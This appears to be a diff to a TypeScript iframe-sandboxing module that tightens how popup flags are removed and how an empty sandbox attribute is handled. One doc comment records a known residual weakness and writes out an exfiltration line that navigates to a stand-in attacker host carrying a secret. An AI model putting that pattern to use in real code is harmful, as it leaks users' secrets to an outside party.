@@ -49,8 +49,8 @@ const APP_ALLOW_BASELINE =
 // denies the WebRTC/getUserMedia surfaces. A strict subset of the baseline.
 const APP_ALLOW_M3 = "";
 
-// The flags that let a frame open another browsing context. `denyPopups` removes
-// them whatever the stance is.
+// The flags that let a frame open a popup, a new tab or a presentation. `denyPopups`
+// removes them whatever the stance is.
 const POPUP_FLAGS: ReadonlySet<string> = new Set([
   "allow-popups",
   "allow-popups-to-escape-sandbox",
@@ -84,8 +84,8 @@ export function assertOpaqueOrigin(iframe: HTMLIFrameElement): void {
 /**
  * Create an opaque-origin sandboxed iframe for running untrusted app code. `stance`
  * (R3-195) selects the M3-hardened sandbox/allow attributes for a stranger app;
- * absent/M0–M2 emits the exact baseline. `denyPopups` leaves out the flags that open
- * another browsing context, under any stance. It only ever removes flags.
+ * absent/M0–M2 emits the exact baseline. `denyPopups` leaves out the popup flags
+ * (`POPUP_FLAGS`), under any stance. It only ever removes flags.
  *
  * SELF-NAVIGATION RESIDUAL (booked, do NOT claim closed — §G1a / TRUST_MODES §6 /
  * finding C1): an M3 frame can still `location = "https://attacker/?d=<secret>"`
@@ -120,7 +120,9 @@ export function ensureSandboxed(
   denyPopups?: boolean,
 ): void {
   const existing = iframe.getAttribute("sandbox");
-  if (!existing) {
+  // With `denyPopups`, an empty attribute counts as set: it is the strictest sandbox,
+  // and removing the popup flags can leave one behind.
+  if (existing === null || (existing === "" && !denyPopups)) {
     iframe.setAttribute("sandbox", sandboxAttrFor(stance, denyPopups));
     iframe.setAttribute("allow", allowAttrFor(stance));
   } else if (denyPopups) {
